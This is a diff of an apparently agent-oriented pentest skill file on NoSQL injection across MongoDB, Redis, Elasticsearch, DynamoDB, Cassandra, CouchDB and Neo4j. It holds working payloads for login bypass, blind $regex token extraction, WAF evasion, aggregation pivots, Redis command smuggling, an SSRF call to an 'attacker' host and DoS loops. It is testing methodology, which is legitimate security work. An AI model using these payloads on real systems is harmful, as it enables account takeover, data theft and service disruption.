@@ -1,6 +1,6 @@
 ---
 name: nosql-injection
-description: NoSQL injection testing covering MongoDB operator injection, authentication bypass, blind extraction, GraphQL variable injection, and Redis/DynamoDB/Elasticsearch/Neo4j-specific attack surfaces
+description: Operator injection and blind $regex extraction across MongoDB, Redis, Elasticsearch, DynamoDB, Cassandra, CouchDB, Neo4j
 class: nosql_injection
 tier: conditional
 display_name: NoSQL Injection (Operator Injection, Document Store Query Flaws)
@@ -24,330 +24,137 @@ closure: document-store queries reject operator objects and type juggling on eve
 ---
 # NoSQL Injection
 
-NoSQL injection exploits the mismatch between how applications pass user input to database queries and how the database engine interprets that input. Unlike SQL injection, NoSQL injection frequently involves operator injection (e.g., MongoDB's `$gt`, `$regex`, `$where`) or structure injection (embedding JSON sub-documents). The attack surface is broad: MongoDB is the dominant target, but Redis, Elasticsearch, DynamoDB, Cassandra, CouchDB, and Neo4j each have distinct injection surfaces. GraphQL resolvers passing variables directly into a backing NoSQL filter are a frequent cross-cutting vector.
+## When this applies
 
-## Attack Surface
+- A JSON body field is passed into `find()`, `findOne()`, `aggregate()`, `updateOne()`, or `deleteMany()` without a per-field type cast.
+- Bracket notation reaches the parser: `username[$ne]=x` under `body-parser` with `extended: true`, PHP `parse_str`, Rails `Rack::Utils.parse_nested_query`.
+- GraphQL input types with `JSON`, `Object`, `Map`, or `Any` scalars — these accept operator objects that a `String!` would reject.
+- A `sort`, `filter`, `projection`, or `pipeline` parameter the client controls, especially in admin tables and saved views.
+- Search endpoints backed by Elasticsearch `query_string`/`simple_query_string`, or by Mongo `$text`/`$regex`.
+- Any Redis, DynamoDB, Cassandra, CouchDB, or Neo4j code path where a command/query string is built by concatenation.
 
-**Input shapes that reach query filters**
-- JSON body parameters parsed straight into query objects
-- Form fields with bracket notation (`field[$ne]=`) coerced into operator objects by Express, PHP, and similar middleware
-- URL-encoded JSON in query strings, headers, and cookies
-- GraphQL variables passed directly into resolver-level NoSQL filters
+## Mature-program reality
 
-**Code patterns that enable injection**
-- Raw filter dicts/objects from user input handed to `find`/`findOne`/`aggregate`
-- String concatenation into Cypher / CQL / Redis commands instead of the driver's parameterized form
-- ODM passthrough: Mongoose `{strict: false}`, Morphia raw `where()`, PyMongo `find()` with unsanitized JSON dicts (legacy `eval()` is fatal)
-- Server-side JavaScript surfaces: `$where`, `$function`, `$accumulator`, CouchDB `_design` views
+The `{"$ne": null}` login bypass is largely dead where Mongoose schemas declare `password: String` — the driver casts the object to `"[object Object]"` and the query fails closed. It still lands where:
 
-**Stores in scope**
-MongoDB (primary), Redis, Elasticsearch, DynamoDB, Cassandra, CouchDB, Neo4j. Couchbase / DocumentDB / HBase / ScyllaDB / Memcached follow the same operator-injection or command-smuggling models — DocumentDB in particular accepts MongoDB payloads unchanged.
+1. The schema uses `Mixed`, `strict: false`, or the raw driver with `req.body` spread into the filter.
+2. The field is not in the schema at all — `findOne({ email, ...req.body })` passes unknown operator keys straight through.
+3. The endpoint is a *search* rather than a login, so there is no password field to cast and the whole body becomes the filter.
+4. A GraphQL `JSON` scalar or a generic "filter" input type carries the object past validation.
 
-## High-Value Targets
+The genuinely under-tested surfaces in 2024-2026 are aggregation pipelines (`$lookup.from` pivots collections), `$where`/`$function` on self-hosted deployments (still enabled; deprecated in 8.0, which means it runs and logs a warning), Elasticsearch `query_string` used as an authorization filter, and blind `$regex` extraction of reset tokens — which needs no JavaScript at all and therefore survives every hardened deployment.
 
-- Login and authentication endpoints (username/password fields)
-- Search and filter APIs (catalog, user search, admin lookup)
-- Password reset and token lookup flows
-- Admin queries filtering by role, plan, or privilege fields
-- Endpoints accepting raw JSON objects as query parameters
+## Fingerprint first
 
-## Reconnaissance
+| Probe | Answer | Implication |
+|---|---|---|
+| `{"username":"admin","password":{"$ne":""}}` | 200 + session | Operator injection, full auth bypass |
+| same | 401 with `CastError` / `ValidationError` | Schema is typed; operators cast to string. Pivot to `$where`, aggregation, or another content type |
+| `username[$ne]=x` on the same route | behaves like the JSON form | `extended: true` / `qs` parser — bracket notation is live |
+| same | treated as literal string `"[$ne]"` | Flat parser; only JSON or dotted keys will work |
+| `{"username":{"$regex":"^a"}}` | 200 vs 401 on `^b` | Boolean oracle on an untyped field — the extraction path |
+| `?q=*` on a search route | all documents | Lucene `query_string` passthrough |
+| `?q=role:admin` | only admins | Field-scoped filter injection — authorization bypass |
 
-### Content-Type and Input Shape
+Two more tells worth one request each: a `500` naming `MongoError`/`BSONTypeError` proves the object reached the driver; a `400` naming `class-validator` or `zod` proves it did not.
 
-- Identify endpoints accepting `application/json` — these can receive operator objects directly
-- Identify endpoints accepting `application/x-www-form-urlencoded` — bracket notation `username[$ne]=x` maps to `{username: {$ne: 'x'}}` in many frameworks (Express `body-parser`, PHP)
-- Determine whether the backend uses Mongoose, native MongoDB driver, or a REST ODM wrapper
+## Test ladder
 
-### Error Fingerprinting
+**Rung 1 — parser shape (2 requests).** Same semantic payload in two shapes: `{"password":{"$ne":""}}` and `password[$ne]=`. Oracle: both succeed → parser-level injection independent of JSON. Only the bracket form succeeds → the JSON route validates but the form route does not, which is itself the finding (two parsers, one policy).
 
-- Send malformed JSON: `{"username": {"$gt": ""}}`
-- Send bracket notation in form data: `username[$gt]=`
-- Look for MongoDB error messages: `MongoError`, `CastError`, `ValidationError`
-- Stack traces revealing collection names, field names, driver version
+**Rung 2 — operator passthrough (3 requests).** `$ne`, `$gt`, `$exists`. Oracle: 200 with a body that differs from the invalid-credential baseline. `$ne` returning 200 is auth bypass; `$gt: ""` is the same thing spelled differently and defeats a `$ne`-specific denylist. `$exists: true` tells you whether the field is present without knowing its value.
 
-### Operator Probe
+**Rung 3 — top-level operator injection.** If the app spreads input, the operator can move up a level:
 
-Test whether operators pass through to the database:
 ```json
-{"username": {"$gt": ""}, "password": {"$gt": ""}}
+{"$or":[{"username":"admin"},{"username":{"$ne":null}}]}
+{"username":"admin","$where":"this.role=='admin'"}
+{"username":{"$in":["admin","root","administrator"]},"password":{"$gt":""}}
 ```
-If authentication succeeds or response differs, operator injection is confirmed.
 
-## Key Vulnerabilities
+Oracle for `$or`: the response is the *first* matching document, so it will be whichever user sorts first — often an admin seeded at install. Confirm by reading a field only that user has.
 
-### MongoDB Authentication Bypass
+**Rung 4 — blind `$regex` extraction (the highest-value rung).** With `{"username":"admin","password":{"$regex":"^PREFIX"}}` as the oracle, walk the secret one character at a time. Binary-search the charset with `^PREFIX[a-m]` — 7 requests per character instead of 94. Target reset tokens, API keys, and remember-me selectors, not password hashes you would still have to crack. This needs no server-side JavaScript and no aggregation, so it is the one technique that survives `javascriptEnabled: false`.
 
-The classic operator injection against login queries of the form `db.users.findOne({username: input.username, password: input.password})`:
+**Rung 5 — aggregation pipeline injection.** `$match`, `$group`, `$sort`, and `$lookup` accept the same operator objects. The high-impact variant is `$lookup.from`:
 
-**JSON body injection:**
 ```json
-{"username": {"$ne": null}, "password": {"$ne": null}}
-```
-Matches the first document where both fields are non-null — typically the first user/admin.
-
-**Form body (bracket notation):**
-```
-username[$ne]=invalid&password[$ne]=invalid
+{"$lookup":{"from":"users","localField":"user_id","foreignField":"_id","as":"u"}}
 ```
 
-**Variations:**
+If the pipeline is user-influenced, this joins a collection the endpoint never intended to expose — cross-tenant read without an IDOR. `$merge`/`$out` at the tail of a pipeline is a write primitive; treat it as destructive and do not run it on production.
+
+**Rung 6 — server-side JavaScript.** `$where` and `$function` execute when `security.javascriptEnabled` is true, which is still the default; 8.0 deprecation means it runs and logs, not that it is off. Two distinct oracles:
+
 ```json
-{"username": "admin", "password": {"$gt": ""}}
-{"username": {"$regex": ".*"}, "password": {"$gt": ""}}
-{"username": {"$in": ["admin", "administrator", "root"]}, "password": {"$gt": ""}}
+{"$where":"this.role=='admin'"}                       // returns documents — direct
+{"$where":"sleep(2000)||true"}                        // timing only — sleep() returns undefined
 ```
 
-### Blind Data Extraction via `$regex`
+`sleep()` returning falsy means zero rows come back; latency is the only signal. Do not read "no results" as "not injectable". `$function` must sit inside an expression context (`$expr`, `$project`, `$addFields`) — a top-level `$function` is silently treated as a field name and looks like a negative.
 
-When the query result is not directly reflected but observable (boolean response, redirect, timing), extract field values character by character using `$regex`:
-```json
-{"username": "admin", "password": {"$regex": "^a"}}
-{"username": "admin", "password": {"$regex": "^b"}}
-...
-```
-Binary search the character space to minimize requests. Works on any string field (token, reset code, API key).
+**Rung 7 — non-Mongo stores.** Only after Mongo-shaped probes fail, because each has a different oracle:
 
-### `$where` JavaScript Injection
+| Store | Injection | Oracle |
+|---|---|---|
+| Redis | `\r\n` in a concatenated `SET`/`GET` argument → RESP command smuggling | new key exists, `CONFIG GET` output, or a `SET` you can read back |
+| Elasticsearch | `q=` Lucene: `*`, `role:admin`, `_exists_:password`, `-role:admin` | document count and field presence |
+| Elasticsearch | `script.source` on `_update`/`_search` if inline scripts allowed | field mutation or `doc['x']` read |
+| DynamoDB | PartiQL `WHERE username = 'x' OR '1'='1'` when concatenated | item count |
+| Cassandra | `' OR '1'='1' ALLOW FILTERING --` in concatenated CQL | row count; no sleep primitive |
+| CouchDB | Mango `{"password":{"$gt":""}}` on `_find` | 200 with docs; also check `_users/_all_docs` unauthenticated |
+| Neo4j | `x'}) RETURN u UNION MATCH (u:User) RETURN u //` | extra nodes; `apoc.load.json` for SSRF if APOC is unrestricted |
 
-If `$where` is enabled, inject server-side JavaScript. Inspect `security.javascriptEnabled` / `--noscripting`, managed-service restrictions, and the installed engine version. Verify operator availability, defaults, and supported functions against that build's documentation or controlled probes; deprecation alone does not mean execution is disabled ([MongoDB documentation](https://www.mongodb.com/docs/manual/reference/operator/query/where/)):
-```json
-{"$where": "function(){return this.role == 'admin'}"}                          // direct filter — returns matching documents
-{"$where": "function(){return this.username == 'admin' && sleep(2000)}"}       // timing oracle only — sleep() returns undefined (falsy), so no documents are returned; observe latency
-```
-`sleep()` is available in older MongoDB for blind extraction via response-time differential.
+### Non-obvious techniques
 
-### `$function` and `$accumulator` (MongoDB 4.4+)
+- **Duplicate-key parser differential.** `{"password":"x","password":{"$ne":""}}` — `JSON.parse` keeps the last value, but some WAF JSON validators and some Go decoders keep the first. The WAF sees a string, the driver sees an operator. One request decides.
+- **Unicode-escaped operator keys.** `{"\u0024ne":""}` and `{"\u0024regex":"^a"}` survive WAF rules that match the literal `$`, because the JSON parser unescapes after inspection. Pair with `\u0024where`.
+- **Dotted-key vs nested-object.** `{"a.b":"c"}` and `{"a":{"b":"c"}}` are equivalent to Mongo but not to sanitizers. If one is stripped, send the other.
+- **`$not` wrapping to defeat a `$ne` denylist.** `{"field":{"$not":{"$eq":"x"}}}` reaches the same predicate through an operator nobody blocked.
+- **`$regex` with `$options:"i"`** widens a case-sensitive match and turns a near-miss into a hit during extraction.
 
-Server-side JavaScript in aggregations. `$function` must live inside an expression context — `$expr`, `$project`, `$addFields`, etc. — not as a top-level filter:
-```json
-{"$expr": {"$function": {"body": "function(doc){return doc.role == 'admin'}", "args": ["$$ROOT"], "lang": "js"}}}
-```
-Gated by the same `javascriptEnabled` parameter as `$where`, but reachable through aggregation endpoints — useful when `$where` is filtered at the query layer but aggregation pipelines remain user-influenceable.
+### Stop rules
 
-### Aggregation Pipeline Injection
+- `$ne`, `$gt`, `$in`, and `$regex` all return the same validation error naming the field type → typed schema, operators dead on that route. Move to aggregation or `$where`; do not try a sixth operator.
+- Both content types produce identical results and a `400` from the validator → the body is schema-validated before the query. Stop.
+- `$where` returns a `$where is not allowed` error (Atlas) → the platform blocks it; do not spend on JavaScript gadgets.
 
-`$match`, `$lookup`, and `$project` stages accept the same operator payloads as `find()`. User-controlled `$lookup.from` is the highest-impact variant — it can pivot the query to a different collection (e.g., from `orders` into `users`) and exfiltrate cross-tenant data.
+## Verification discipline
 
-### Redis Command Injection
+- **Baseline** is a wrong password (`{"username":"admin","password":"wrong"}`) returning 401. The true probe must return 200 *and* a body that differs from baseline in the same way a real login does — a session cookie, a token, a redirect to `/dashboard`.
+- **Control** for `$regex` extraction: a deliberately wrong prefix (`^ZZZ`) must return 401 on every iteration. If it ever returns 200, your oracle is noise.
+- A 200 with an empty body, or a 500 with a Mongo stack trace, is not auth bypass. The session artifact is.
+- For `$where` timing: 3 baseline samples, 3 sleep samples, and a `sleep(0)` control. Median delta ≥ 1.5 s with the control at baseline.
+- For aggregation `$lookup`: prove the joined collection contains a document the endpoint should not expose, and name the tenant boundary it crosses.
+- Do not claim ReDoS (`^(a+)+$`) as impact — it is a DoS, it is usually out of scope, and it will get the report closed.
 
-When Redis commands are constructed by string concatenation:
-```python
-redis.execute_command(f"SET {user_key} {value}")
-```
-Inject newline characters (`\r\n`) to inject additional Redis commands (RESP protocol injection):
-```
-key\r\nSET backdoor attacker_controlled\r\nSET dummy
-```
+## Evidence to file
 
-### Elasticsearch Query String Injection
+- Exchange IDs for baseline (wrong password), true probe, and false control.
+- The exact JSON body or bracket-notation string, including the Content-Type that carried it.
+- For extraction: the recovered prefix, the number of requests, and the final full value — redact the middle of a live secret but keep enough to prove it.
+- For aggregation: the pipeline JSON and the foreign collection name.
+- For `$where`: the timing distribution and the control, not a single elapsed time.
+- Principal pair when the impact is cross-tenant (`register_principal`, `replay_across_principals`).
 
-`query_string` and `simple_query_string` accept Lucene syntax. User input flowing directly:
-```
-q=normal+search            →   normal results
-q=*                        →   all documents
-q=role:admin               →   filter by field
-q=_exists_:password_hash   →   existence probe
-```
+## Dead ends
 
-For Painless script injection via `_update`:
-```json
-{"script": {"source": "ctx._source.role = params.r", "params": {"r": "admin"}}}
-```
-If the `source` field is user-controlled, inject arbitrary Painless.
+- `{"$ne":null}` against any Mongoose schema that declares the field as `String` — cast to `"[object Object]"`, fails closed.
+- `$where` with `this.password.match(...)` on Atlas — Atlas disables server-side JavaScript per platform policy, not per version.
+- `$regex` on a hashed password — you get the hash and still need to crack it. Target tokens instead.
+- Prototype pollution as a *query* primitive (`{"__proto__":{"$ne":""}}`) — most drivers copy own properties only; this belongs in `prototype_pollution`, not here.
+- `$where` infinite loops and huge `$in` arrays — DoS, out of scope, and it burns the target.
+- Trying Redis `CONFIG SET dir` + `SAVE` webshell through an *application* injection — you need full command execution on the Redis socket first; that is `ssrf` territory.
 
-### DynamoDB FilterExpression Injection
+## Chain opportunities
 
-PartiQL injection allows expansion of intended queries:
-```sql
--- Intended:
-SELECT * FROM Users WHERE username = 'input'
+| Primitive | Chains into |
+|---|---|
+| `nosql_auth_bypass` | session for the first user in the collection → often an admin → `broken_function_level_authorization` |
+| `nosql_regex_extract` of a reset token | `account_takeover` via the reset endpoint |
+| `nosql_lookup_pivot` | cross-tenant read across collections, no object ID needed |
+| `nosql_where_exec` | timing/DNS side channel → `rce` if a Node driver gadget is reachable |
+| `es_query_string_injection` | filter bypass on a tenant-scoped index → `idor`-equivalent impact |
+| `redis_resp_smuggling` | write to a queue or cache key the app trusts → session forgery |
 
--- Injected:
-SELECT * FROM Users WHERE username = 'x' OR '1'='1
-```
-
-### Cassandra CQL Injection
-
-CQL is SQL-shaped, so injection follows the SQL pattern when input is concatenated instead of bound via `session.prepare()`:
-
-```
-username: ' OR '1'='1' ALLOW FILTERING --
-username: 'x' OR token(username) > token('a') ALLOW FILTERING --
-```
-
-No `SLEEP` or OOB primitive natively — detection is boolean/error-based only.
-
-### CouchDB Mango and View Injection
-
-Mango selectors on `_find` accept operator payloads in the same shape as MongoDB:
-```json
-POST /db/_find  { "selector": {"username": "admin", "password": {"$gt": ""}} }
-POST /db/_find  { "selector": {"role": {"$regex": "^admin"}} }
-```
-
-`_design` document injection — if user input flows into a design doc's `views.<name>.map`, the JavaScript runs server-side in the Couch sandbox on every view query:
-```json
-{"views": {"x": {"map": "function(doc){ emit(doc._id, doc) }"}}}
-```
-
-Also probe `_all_docs?include_docs=true` for unscoped enumeration and check for admin-party misconfigurations (`_users/_all_docs` reachable without auth) before payload work.
-
-### Neo4j Cypher Injection
-
-When user input is concatenated into Cypher rather than passed as a parameter (`$param`):
-```python
-# Vulnerable
-session.run(f"MATCH (u:User {{name: '{name}'}}) RETURN u")
-
-# Injected: name = x'}) RETURN u UNION MATCH (u:User) RETURN u //
-```
-
-**APOC abuse** (when `apoc.*` procedures are enabled via `dbms.security.procedures.unrestricted`):
-- `CALL apoc.load.json('http://attacker/x')` — SSRF and external data fetch
-- `CALL apoc.cypher.run("...", {})` — dynamic query execution from a string
-- `CALL dbms.security.listUsers()` — user enumeration on misconfigured Community Edition
-
-### GraphQL Variable Injection
-
-Resolvers passing variables straight into a backing NoSQL filter are a common chained vector:
-```graphql
-query Login($input: UserFilter!) {
-  user(filter: $input) { id role }
-}
-```
-With `$input` reaching `db.users.findOne(input)`, send:
-```json
-{"input": {"username": "admin", "password": {"$ne": ""}}}
-```
-Use introspection (`__schema`, `__type`) to enumerate which input types accept arbitrary objects — those are the operator-injection candidates.
-
-### Server-Side JavaScript Detection and DoS
-
-Fingerprint SSJS state before investing in `$where` / `$function` payloads:
-```javascript
-db.adminCommand({getParameter: 1, javascriptEnabled: 1})
-```
-
-DoS surface (use only with explicit authorization scope):
-- **ReDoS**: `{"field": {"$regex": "^(a+)+$"}}` against long values triggers catastrophic backtracking
-- **Large `$in` arrays**: thousands of values force linear scans on unindexed fields
-- **Infinite `$where` loops**: `{"$where": "while(true){}"}` if SSJS is enabled without query timeouts
-- **Heavy aggregations**: chained `$lookup` across large unindexed collections
-
-## Bypass Techniques
-
-> **Read this before you decide `$where` is dead.** The widely repeated claim that server-side JavaScript
-> was "disabled since MongoDB 4.4" is wrong, and believing it costs a real finding. `security.javascriptEnabled`
-> still defaults to **true**; `$where` was **deprecated in 8.0**, which means it still executes and MongoDB
-> logs a deprecation warning. That warning is a *detection lever for the defender*, not a mitigation for you.
-> The accurate 2026 position is: probe it, and treat execution as expected on a self-hosted or default-configured
-> deployment; managed services (Atlas) restrict it separately, which is a per-platform question, not a version one.
->
-> Two consequences for the probe:
-> - A `$where` that returns documents is the direct case. A `$where` that only *evaluates* (a `sleep`, an
->   expensive loop) is a timing oracle — `sleep()` returns `undefined` (falsy), so no documents come back
->   and latency is the only signal. Do not read "zero rows" as "not injectable".
-> - The deprecation warning is a **server-side log line you cannot see**. Never record "deprecated" as the
->   kill reason; record either the driver rejecting the operator or the query returning a validation error.
-
-**Type Coercion**
-- Send operators as arrays: `{"$gt": [""]}` — some drivers coerce arrays
-- Mix string and object types in the same request to trigger parser branches
-
-**Encoding**
-- URL-encode brackets: `username%5B%24ne%5D=x` → `username[$ne]=x`
-- Double-encode for WAFs sitting in front of JSON-parsing backends
-
-**Operator Alternatives**
-- `$nin` (not in), `$exists: false`, `$type` — alternative operators that reach the same result when `$ne` is filtered
-- `$regex` for blind extraction — the oracle is a boolean whose truth you control per character:
-  `{"username":{"$regex":"^a"}}` returns the admin row, `{"username":{"$regex":"^b"}}` does not.
-  Walk the prefix one character at a time. This is the cheapest full credential recovery in the class and
-  it needs no JavaScript at all, so it survives every `javascriptEnabled: false` deployment.
-- `$expr` / `$function` in an aggregation: `$function` must sit inside an expression context (`$expr`,
-  `$project`, `$addFields`), not as a top-level filter. A top-level `{"$function": …}` is silently treated
-  as a field name, which reads as "no injection" when it is a syntax mistake.
-- `$not` wrapping another operator: `{"field": {"$not": {"$eq": "value"}}}`
-- `$expr` with `$ne` for complex comparisons: `{"$expr": {"$ne": ["$password", "wrong"]}}`
-
-**Structure Manipulation**
-- Dotted-key vs nested object: `{"a.b": "c"}` vs `{"a": {"b": "c"}}` — sanitizers often strip one form but pass the other
-- Array vs object operator wrapping: some parsers treat `["$or", ...]` as operator arrays
-- Prototype pollution: `__proto__` and `constructor.prototype` keys in JSON bodies polluting Object prototypes consumed downstream by query builders
-- `$regex` case-insensitive flag (`"$options": "i"`) widens matches that case-sensitive filters miss
-
-## Autonomous Metis Tool Orchestration for NoSQL Injection
-
-In enterprise environments, NoSQL injection is tested across format parsers, blind differential oracles, and WAF evasion strategies.
-
-### 1. Zonal Transmutation (JSON vs Bracket Notation)
-Many Node.js/Express applications use different body-parsing middleware for form-data vs JSON:
-- Test JSON injection: `{"password": {"$gt": ""}}`.
-- If blocked or rejected, transmute to form-urlencoded using `repeat_request(request_id, modifications={"transmute_zone": "form"})` with bracket notation: `password[$gt]=`.
-- Transmute back to JSON using `repeat_request(request_id, modifications={"transmute_zone": "json"})` if the form-based endpoint is unvulnerable but its underlying API parser accepts JSON.
-
-### 2. Autonomous WAF Evasion via Unicode Escapes
-When Cloudflare or AWS WAF blocks literal `$gt`, `$ne`, or `$regex` keys:
-- Craft NoSQL evasion mutations in custom scripts (e.g. `$where` functions, regex pattern matching, parameter pollution).
-- Replay JSON payloads with unicode-escaped dollar signs:
-  - `{"username": {"\u0024gt": ""}}`
-  - `{"password": {"\u0024regex": "^admin"}}`
-  The WAF string inspection rule checks for literal `$` or `$gt`, but JSON parsers (`JSON.parse()`) seamlessly unescape `\u0024` to `$` prior to passing the object into the ODM query builder.
-
-### 3. Deterministic Boolean Oracle for Blind Extraction
-When extracting tokens, hashes, or credentials character-by-character via `$regex`:
-- Avoid manual diffing. Use `verify_boolean_differential(baseline_request_id=known_match_req_id, true_request_id=probe_req_id, false_request_id=mismatch_req_id)` (which automatically normalizes volatile CSRF tokens, UUIDs, and timestamps) to certify boolean differential behavior.
-
-### 4. Primitive Recording
-- Record confirmed NoSQL operator evaluation via `record_primitive(primitive_type="nosql_operator_injection", value=param_and_operator, source_surface=path, description="Query parameter or JSON field evaluates NoSQL comparison/regex operators")`.
-
-## Testing Methodology
-
-1. **Identify query-receiving endpoints** — login, search, filter, lookup
-2. **Determine input format** — JSON body vs form fields vs URL params
-3. **Send error-probing payloads** — malformed operator objects; watch for MongoDB/driver errors
-4. **Attempt operator injection** — `$ne`, `$gt`, `$regex` against login endpoint
-5. **Confirm boolean oracle** — response, status, redirect differs between true/false predicates
-6. **Extract data blindly** — character-by-character `$regex` on sensitive fields (token, reset code)
-7. **Test `$where`** — if older MongoDB version detected, attempt JavaScript sleep-based timing
-8. **Probe aggregation endpoints** — inject operators into `filter`/`match`/`sort` fields
-9. **Test non-MongoDB stores** — Elasticsearch `query_string`, Redis command construction, DynamoDB PartiQL, CouchDB Mango selectors, Neo4j Cypher concatenation, Cassandra CQL
-10. **Test GraphQL resolvers** — submit operator objects via variables on any input type that reaches a NoSQL filter; use `__schema` introspection to enumerate candidates
-
-## Validation
-
-1. Demonstrate authentication bypass: send operator payload, confirm login succeeds for any/first account
-2. Extract a verifiable secret (password hash, reset token, API key) via `$regex` blind extraction
-3. Show at least two distinct operator payloads working to rule out coincidence
-4. Provide before/after: normal request returns 401, injected request returns 200
-5. For `$where`: show timing differential with/without `sleep()`
-
-## False Positives
-
-- Framework-level query builder that casts input to string before constructing the query (Mongoose `strict` mode on)
-- Input sanitization stripping operator keys before they reach the driver
-- Endpoints that accept JSON but cast the `password` field to string — operator object becomes `[object Object]`
-- Response differences caused by validation errors, not actual operator execution
-
-## Impact
-
-- Authentication bypass granting access to arbitrary or all accounts
-- Full extraction of sensitive fields (tokens, hashed passwords, PII) via blind regex enumeration
-- Privilege escalation by querying admin/superuser records directly
-- Data exfiltration at scale via widened `$ne`/`$regex`/`$gt` filters
-- Server-side JavaScript execution via `$where` on unpatched MongoDB instances
-
-## Pro Tips
-
-1. Always try both JSON body (`{"field": {"$ne": null}}`) and bracket-notation form (`field[$ne]=`) — different middleware handles them differently
-2. Target reset token and API key fields with `$regex` extraction, not just passwords
-3. Check MongoDB version via error messages or `/admin/serverStatus`; `$where` is active by default on pre-7.0 instances — that includes 4.4–6.x targets where `javascriptEnabled` was deprecated but not yet disabled, making them still exploitable unless explicitly hardened
-4. For Elasticsearch, try `_cat/indices`, `_mapping`, and `_search` with `query_string: *` before attempting script injection
-5. Combine authentication bypass with a second request to `/admin` or `/api/users` to escalate impact
-6. Automate `$regex` extraction with binary search: 7 requests per character vs 94 with linear search
-7. GraphQL resolvers are an underexplored entry point — try operator objects in any input type that reaches a NoSQL filter, and use introspection to find candidate fields
-
-## Summary
-
-NoSQL injection exploits the same root cause as SQL injection — user input controlling query structure — but through operator embedding rather than syntax breaking. MongoDB is the primary target; enforce schema validation, use parameterized equivalents (strict mode, typed schemas), and never pass raw user input as a query object.
+Record `nosql_operator_injection`, `nosql_regex_oracle`, `nosql_lookup_pivot`, and `es_filter_bypass` with the parameter and the exact operator. The `$regex` oracle is worth recording even at zero immediate impact — it converts any future leaked username into a token dump.
